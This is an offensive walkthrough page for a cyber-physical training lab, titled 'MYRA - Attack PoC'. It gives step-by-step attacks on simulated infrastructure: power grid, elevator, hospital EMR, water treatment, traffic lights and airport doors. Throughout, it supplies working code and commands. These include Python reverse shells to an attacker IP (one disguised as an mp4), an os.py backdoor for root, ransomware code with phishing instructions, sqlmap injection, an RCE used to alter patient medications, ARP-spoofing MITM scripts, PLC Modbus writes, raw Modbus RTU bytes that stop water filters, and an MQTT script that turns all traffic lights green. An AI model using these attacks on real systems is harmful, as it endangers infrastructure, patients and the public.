@@ -1,0 +1,582 @@
+Attack Notes
+Introductions to the Gramax Phygital lab.
+page.toc
+comments.sdTitle
+page.lastEditedBy
+Administrator
+01/08/2025
+MYRA - Attack PoC
+Disclaimer
+The sample walkthroughs presented in this document are intended for reference purposes only. The technical details and procedures outlined may differ from actual scenarios. Users should adapt and verify these examples in accordance with their specific systems and contexts.
+
+Note: Make sure you take backup/snapshot of Virtual machines while performing an attack on it and restore it once the attack is done.
+
+ 
+
+MQTT Listener 
+Scenarios: Power Grid Substation, Data Center, Metro & Elevator. 
+
+Vulnerability: Modbus
+
+Step 1: msfconsole
+
+Step 2: search modbus
+
+Step 3: use  auxiliary/scanner/scada/modbusclient  
+
+Step 4: set rhosts PLC_IP
+
+Step 5: set data_address 0  (Input needed from node red: Assumption)
+
+Step 6: Run
+
+MQTT Attack
+Above payload remains the same: 
+
+Step 1: set action WRITE_REGISTERS
+
+Step 2: set data value
+
+Step 3: run
+
+Power Plant
+Vulnerability: Internally Exposed ISO-TSAP (Unsecure Protocol)
+
+Protocol: TCP 
+
+Port: 102
+
+Exploit: S7COMM ‘STOP’ Command
+
+Step 1: Download the malware https://github.com/RoseSecurity/SIMATIC-SMACKDOWN
+
+Step 2:  Update the malware according to your requirement if needed and compile it.
+
+make build
+Step 3: Run the malware
+
+./simatic_smackdown
+ 
+
+Billboard:
+Step 1: Nmap script scan against FTP
+
+nmap --script=ftp-anon 172.16.17.202
+ 
+
+
+Step 2: Prepare a reverse shell with mp4 extension:
+
+#reverse_shell.mp4
+python3 -c "import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"<Attacker_IP>\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fil eno(),2);pty.spawn(\"/bin/bash\")"
+Step 3: Login into ftp as an anonymous user and upload the reverse shell file with the mp4 extension
+
+ftp 172.16.17.202
+#put username and password as 'anonymous'
+put <filename.mp4>
+Step 4: Start a listener on port 4444 and wait for some time to get a reverse shell.
+
+nc -lvnp 4444
+Step 5: Check the file from FTP: .scripts/manage_videos.py to find out if the script is running as root
+
+The program uses the os library.
+
+Step 6: Check the permissions for the os library.
+
+Check file location
+python3 -c "import os; print(os.__file__)"
+ 
+
+Check permissions to find out if it has write permissions:
+ls -l <file_path>
+Step 6: Update the os library file to get a root shell on your machine. Write a Python script to update the os library. Move to /tmp directory and write the script here
+
+echo 'with open("/usr/lib/python3.9/os.py", "a") as file:' > modify_os.py
+echo '    file.write("""' >> modify_os.py echo 'def reverse_shell():' >> modify_os.py
+echo '    import socket, subprocess, os' >> modify_os.py
+echo '    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)' >> modify_os.py
+echo '    s.connect(("<IP>", 5555))' >> modify_os.py # Replace with the attacker's IP
+echo '    os.dup2(s.fileno(), 0)' >> modify_os.py
+echo '    os.dup2(s.fileno(), 1)' >> modify_os.py
+echo '    os.dup2(s.fileno(), 2)' >> modify_os.py
+echo '    subprocess.call(["/bin/bash"])' >> modify_os.py
+echo 'reverse_shell()' >> modify_os.py
+echo '""")' >> modify_os.py
+Step 7: Start a reverse shell on your machine:
+
+nc -lvnp 5555
+Step 8: Execute the python program you created:
+
+python3 modify_os.py
+Step 9: Now you get a roor shell. Move around and check the folder that stores the ad videos(/home/alpha/approvedFiles) that are displayed on the billboard. You can put your malicious video there and remove other videos.
+
+ 
+
+Stock Exchange
+Attack: Ransomware/malware deployment via phishing
+
+Email id: stockexchangecpsmyra@gmail.com
+
+Step 1: Write a Malware script
+
+from Crypto.Cipher import AES
+from Crypto.Random import get_random_bytes
+import os
+# File paths
+file_path = "/home/alpha/Documents/secret.dat"
+key_file_path = "/home/alpha/Documents/encryption_key.bin"
+# Function to pad data to be multiple of 16 bytes (AES block size)
+def pad(data):
+    return data + b"\0" * (AES.block_size - len(data) % AES.block_size)
+# Function to encrypt the file
+def encrypt_file(file_path, key, iv):
+    # Read the file's content
+    with open(file_path, "rb") as file:
+        plaintext = file.read()
+    # Pad the plaintext to a multiple of 16 bytes
+    padded_plaintext = pad(plaintext)
+    # Create AES cipher
+    cipher = AES.new(key, AES.MODE_CBC, iv)
+    # Encrypt the data
+    ciphertext = cipher.encrypt(padded_plaintext)
+    # Overwrite the file with encrypted data
+    with open(file_path, "wb") as encrypted_file:
+        encrypted_file.write(ciphertext)
+    print(f"{file_path} has been encrypted.")
+# Function to generate a random AES key and IV
+def generate_key_and_iv():
+    key = get_random_bytes(32)  # AES-256 requires a 32-byte key
+    iv = get_random_bytes(16)  # AES block size is 16 bytes
+    return key, iv
+# Function to save the encryption key and IV to a separate file
+def save_key_and_iv(key, iv, key_file_path):
+    with open(key_file_path, "wb") as key_file:
+        key_file.write(key + iv)
+    print(f"Encryption key and IV saved to {key_file_path}")
+# Main function to simulate ransomware encryption
+def ransomware_simulation():
+    # Generate AES encryption key and IV
+    key, iv = generate_key_and_iv()
+    # Encrypt the file
+    encrypt_file(file_path, key, iv)
+    # Save the encryption key and IV to a separate file (for decryption later)
+    save_key_and_iv(key, iv, key_file_path)
+if __name__ == "__main__":
+    ransomware_simulation()
+Step 2: Write a phishing email to stockexchangecpsmyra@gmail.com with the malware attached.
+
+Include words like a free reward to tempt the user to download the attachment.
+
+
+Step 3: Wait for the script to download and be executed.
+
+ 
+
+Elevator
+Protocol: Modbus Application protocol
+
+PLC IP address: 172.16.17.129
+
+Step 1: Do a port scan on the PLC to identify port 502 running Modbus Application Protocol open.
+
+nmap -p 502 <IP>
+Step 2: Use Metasploit framework’s auxiliary/scanner/scada/modbusclient and set the required values to read the register values.
+
+msfconsole
+use auxiliart/scanner/scada/modbusclient
+set rhosts 172.16.17.129
+set data_address 1
+Step 3: Ask someone to control the elevator from the dashboard
+
+Step 4: Capture the register values by running the auxiliary  continuously until you capture the register values
+
+run
+Step 5: Similarly capture values for different floors by setting data_address to 0,1,2,3,4
+
+Step 6: Modify the auxiliary to set the action to write_registers and set the data value to the captured one and run the auxiliary to control the elevator.
+
+ 
+
+Smart Meter
+Smart  Meter App : http://172.16.17.216
+
+Vulnerability: Authenticated SQLi Injection 
+
+Protocol: TCP 
+
+Credentials : Admin -  admin@gmail.com : ‘Password@123’,  
+
+User -  akash@gmail.com : ‘akash123’
+
+Step 1: Recon and find that the coupon code parameter available after logging in as a normal user is vulnerable to SQLi injection. 
+
+Step 2: Use the Burp suite to intercept the http request and gather the session data, the target URI & POST data. 
+
+Step 3: STEP 3: use SQLmap to target the coupon_code parameter to enumerate database info to log in as administrator. 
+
+PoC command: 
+
+sqlmap -u "http://172.16.17.216/user/recharge.php" --data "recharge=coupon&coupon_code=sdf&submit_recharge=" --cookie="PHPSESSID=fcqp2a3c96rjl5gor3cunad102" --referer="http://172.16.17216/user/recharge.php" -p coupon_code --dbs
+Step 4: Exploit further to dump the table and get the admin credentials
+
+Step 5: Login as admin into the application and generate coupons for free to get a free electricity supply.
+
+ 
+
+Metro
+IP Address: 172.16.17.127
+
+Vulnerability: Modbus
+
+Protocol: TCP
+
+Port: 502
+
+Exploit: Modbus Write COIL
+
+Step 1: Do a port scan on the PLC to identify port 502 running Modbus Application Protocol open
+
+Step 2: Try the attack on Modbus to realize that the interlocking mechanism (ladder logic does not allow tampering)
+
+Step 3: Write directly to PLC coils and see the effect
+
+msfconsole
+user auxiliary/scanner/scada/modbusclient
+set action write_coil
+set data_address 0
+set data 1
+run
+ 
+
+Hospital
+IP Address: http://172.16.17.217/openemr 
+
+Vulnerability: Authenticated RCE
+
+Protocol: TCP 
+
+Port: 80
+
+Exploit: https://github.com/EmreOvunc/OpenEMR_Vulnerabilities/ 
+
+Accountant Credentials : sahil:sahil
+
+Step 1: Enumerate the version & tech stack of the public-facing web application
+
+Step 2: From the enumerated version, look for an appropriate exploit, the exploit code at  https://github.com/EmreOvunc/OpenEMR_Vulnerabilities  - OpenEMR 5.0.1
+
+Step 3: Update the code if required to get a reverse shell
+
+Step 4:  Since it is authenticated RCE, use the accountant’s credentials sahil:sahil to perform the attack.
+
+Step 5: Start a listener on the attacker machine and open the connect back URL to get the reverse shell
+
+nc -lvnp 4444
+Step  6: Update the exploit code to get a reverse shell to your IP and Run the exploit. [Updated exploit is available in the Kali VM on the server]
+
+Step 7:  Explore the system to find configuration files for phpmyadmin(C:\Apache24\htdocs\phpMyAdmin\config.inc.php) to find the login credentials (root:hacker@123).
+
+Step 8: After successful login into phpmyadmin, update the corresponding table to alter the medications of the patient.
+
+ 
+
+Gas sensors
+IP Address: 172.16.17.207 and 172.16.17.104
+
+Vulnerability: Authenticated RCE
+
+Protocol: WebSocket
+
+Step 1: Perform ARP poisoning on the two IP addresses 172.16.17.207 and 172.16.17.104 using ettercap. 
+
+Step 2: Using Wireshark capture the websocket data and analyze the data format. 
+
+Step 3: Write a Python program to send false data via WebSocket continuously
+
+Sample program:
+
+import asyncio
+import websockets
+async def inject_fake_data():
+    # WebSocket server endpoint
+    uri = "ws://172.16.17.207:1880/gas/H2"
+    try:
+        async with websockets.connect(uri) as websocket:
+            # Inject fake data
+            fake_payload = "H2:99.99,"  # Very high fake value
+            while True:
+                await websocket.send(fake_payload)
+                print(f"Sent fake data: {fake_payload}")
+                #await asyncio.sleep(1)  # Send data at 1-second intervals
+    except Exception as e:
+        print(f"Error: {e}")
+# Run the script
+asyncio.run(inject_fake_data())
+ 
+
+Kiosk
+IP Address: 172.16.17.112 
+
+Attack: MITM
+
+Protocol: HTTP
+
+Port: 80
+
+Step 1: Perform ARP poisoning on 172.16.17.112 and 172.16.17.100 using ettercap.
+
+Step 2: Capture the packets in wireshark while someone operates the kiosk. Analyze the packets as data is going in what format when someone enters correct PNR as well as incorrect PNR.
+
+Step 3: Forward traffic to mitmproxy (port 8080)
+
+sudo iptables -t nat -A PREROUTING -p tcp --dport 80 -j DNAT --to-port 8080
+Step 4: Write a Python program to modify responses
+
+Sample program(this program modifies the wrong PNR to generate false passes):
+
+#script.py
+from mitmproxy import http
+def response(flow: http.HTTPFlow) -> None:
+    if '"success":1' in flow.response.text:
+        flow.response.text = '{"success":0,"message":"No passenger found"}'
+    elif '"success":0' in flow.response.text:
+        flow.response.text = '{"success":1,"pnr":"BCD81Z","flight":"G8 719","carrier":"Go Air","name":"Riddhish","destination":"Guwahati","gate":"5","seat":"37B"}'
+Step 5: run mitmproxy with the script.
+
+mitmproxy -s script.py
+Post testing: Clear the forwarding:
+
+sudo iptables -F
+sudo iptables -t nat -F
+ 
+
+Airport doors
+IP Address : 172.16.17.123, 172.16.17.124, 172.16.17.125
+
+Protocol: OPC UA
+
+Port: 4840
+
+Step 1: Identify the PLC IP addresses by doing a nmap scan on the local network.
+
+Step 2: Try to connect to the PLC using “UA expert” OPC UA client or any other OPC UA client to find out if it requires authentication.
+
+Step 3: Download opalopc a OPC UA vulnerability scanner using which you can brute force the OPC UA credentials.
+
+Run command:
+
+opalopc -vv opc.tcp://<PLC_IP_address>:4840 -B <usernamepassword_file>
+The brute-force dictionary should be in username: password format 
+
+ Step 4: opalopc will generate a report in HTML format. Open it to find the brute-forced credentials. 
+
+Step 5: Using these credentials connect to the PLC using the OPC UA client.
+
+Step 6: Under objects, select ‘Door’. 
+
+
+Step 7: On the right-hand side under Attributes find the respective value that controls the doors. 
+
+Step 8: Change this value and see the doors opening and closing
+
+
+ 
+
+Fire sensors
+IP Address : 172.16.17.113 (Server) and 172.16.17.103, 172.16.17.104, 172.16.17.108, 172.16.17.109
+
+Protocol: CoAP
+
+Attack: MITM
+
+Port: 5684
+
+Step 1: Start ettercap 
+
+sudo ettercap -G
+Step 2: Scan for hosts and add “172.16.17.113” to target 1 and any other IP fire sensor IP address to target 2. 
+
+Step 3: Start ARP poisoning. 
+
+Step 4: Open Wireshark to capture the data packets. Apply filter ‘coap’ to show only coap data.
+
+Step 5: Analyze the data format and write a ettercap filter to alter the values
+
+Sample filter file to change data from true to false
+
+coap_filter.ecf
+
+if (ip.proto == UDP && udp.dst == 5683){
+replace("true", "false");
+}
+Step 6: Compile the file:
+
+etterfilter coap_filter.ecf -o coap_filter.ef
+Step 7: Load the filter in ettercap: go to ettercap menu→ filters → load filter → select the compiled coap_filter.ef file
+
+ 
+
+Airplane Parking and Air quality sensor
+IP Address : 172.16.20.101(airplane parking) and 172.16.17.207 (Air sensors)
+
+Protocol: MQTT
+
+Vulnerability: Insecure MQTT Protocol
+
+Port: 1883
+
+Step 1: nmap scan the IP address to find the mqtt port 1883 running.
+
+Step 2: Use the MQTT wildcard ‘#’ to subscribe to all the topics and receive the data.
+
+mosquitto_sub -h <broker_IP> -t '#' -p 1883 -v
+Step 3: Observe the data that you receive and the topic names.
+
+Step 4: Write a Python program to continuously send false data to the MQTT broker
+
+Sample Python program to publish false data to the broker
+
+
+Step 5: Run the program and observe the dashboard with the surge in the particular sensor value.
+
+ 
+
+Water Treatment
+Vulnerable Device: Moxa
+
+Vulnerability: Modbus RTU 
+
+Protocol: TCP 
+
+Moxa IP : 172.16.17.133
+
+Port : 4001
+
+Step 1: Recon and learn that moxa nport device exists in the water treatment plant.
+
+Step 2: Use the Modbus command generator program to generate Modbus RTU commands in HEX format (for example ‘01100000000102014D67F5’ is achieved by trial and error and stops the filters in the water treatment plant)
+
+
+Step 3: Run the Python one-liner to inject Modbus RTU commands into port 4001 port of Moxa and see the effect on the model
+
+python3 -c "import sys; sys.stdout.buffer.write(bytes.fromhex('01100000000102014D67F5'))" | nc 172.16.17.113 4001
+ 
+
+HVAC
+Protocol : Modbus (TCP)
+
+IP : 172.16.17.126
+
+Ports : 502
+
+Step 1: Do a port scan on the PLC to identify port 502 running Modbus Application Protocol open.
+
+nmap -p 502 172.16.17.126
+
+Step 2: Use metasploit framework’s auxiliary/scanner/scada/modbusclient and set required values to read the register values.
+
+msfconsole
+use auxiliart/scanner/scada/modbusclient
+set rhosts 172.16.17.126
+set data_address 1
+Step 3: Ask someone to control the HVAC coolant from the dashboard
+
+Step 4: Capture the register values by running the auxiliary  continuously until you capture the register values
+
+run
+Step 5: Modify the auxiliary to set action to write_registers and set data value to the captured one and run the auxiliary to control the coolant.
+
+set action write_register
+set data 333 #coolant off
+set data 111 #coolant on
+run
+ 
+
+Toll Plaza
+Target : Toll plaza RFID reader
+
+Vulnerability : Vulnerable RFID Cards
+
+Protocol : RFID Mifare 
+
+Step 1: Equip yourself with a RFID cloning device.
+
+Step 2: Use the read RFID feature and place the RFID card to be cloned on the device.
+
+Step 3: Once the data is recorded, get a writable RFID card and use the write feature to write the captured data onto the new card.
+
+Step 4: Use the new cloned card to get unauthorized access at the toll plaza.
+
+ 
+
+Baggage Reclaim
+Protocol : OPC UA(TCP)
+
+IP : 172.16.17.130
+
+Port : 4840
+
+Step 1: Identify the PLC IP addresses by doing a nmap scan on the local network.
+
+Step 2: Try to connect to the PLC using “UA expert” OPC UA client or any other OPC UA client to find out it requires authentication.
+
+Step 3: Download opalopc a OPC UA vulnerability scanner using which you can brute force the OPC UA credentials.
+
+Run command:
+
+opalopc -vv opc.tcp://<PLC_IP_address>:4840 -B <usernamepassword_file>
+The bruteforce dictionary should be in username:password format 
+
+Step 4: opalopc will generate a report in html format. Open it to find the brute forced credentials. 
+
+Step 5: Using these credentials connect to the PLC using the OPC UA client.
+
+Step 6: Under objects, select the object controlling the reclaim belt. 
+
+Step 7: On the right hand side under Attributes find the respective value that controls the baggage reclaim belt. 
+
+Step 8: Change this value and see the effect on the model.
+
+ 
+
+Traffic Lights
+Protocol : MQTT
+
+IP : 172.16.17.208
+
+Ports : 1883
+
+Step 1: nmap scan the IP address to find the mqtt port 1883 running.
+
+Step 2: Use the MQTT wildcard ‘#’ to subscribe to all the topics and receive the data.
+
+mosquitto_sub -h 172.16.17.208 -t '#' -p 1883 -v
+Step 3: Ask someone to control the traffic lights manually from the dashboard
+
+Step 4: Observe the data that you receive and the topic names.
+
+You can see the topics “t1/control/r”, “t1/control/y”,etc. receiving message “1”
+
+Step 5: Write a python program to continuously send MQTT message to  turn on all the green lights. 
+
+Sample python program to publish false data to the broker
+
+import paho.mqtt.client as mqtt
+import time
+broker = "172.16.17.208"
+port = 1883
+green_topics = ["t1/control/g", "t2/control/g", "t3/control/g", "t4/control/g"]
+client = mqtt.Client()
+try:
+    client.connect(broker, port)
+    while True:
+        for topic in green_topics:
+            client.publish(topic, "1")
+        time.sleep(0.2) #small delay
+except KeyboardInterrupt:
+    print("Program interrupted by user. Exiting...")
+finally:
+    client.disconnect()
+Step 6: Run the program and observe the traffic lights on the model. All the green lights should get on creating a situation of chaos.
+
+ 
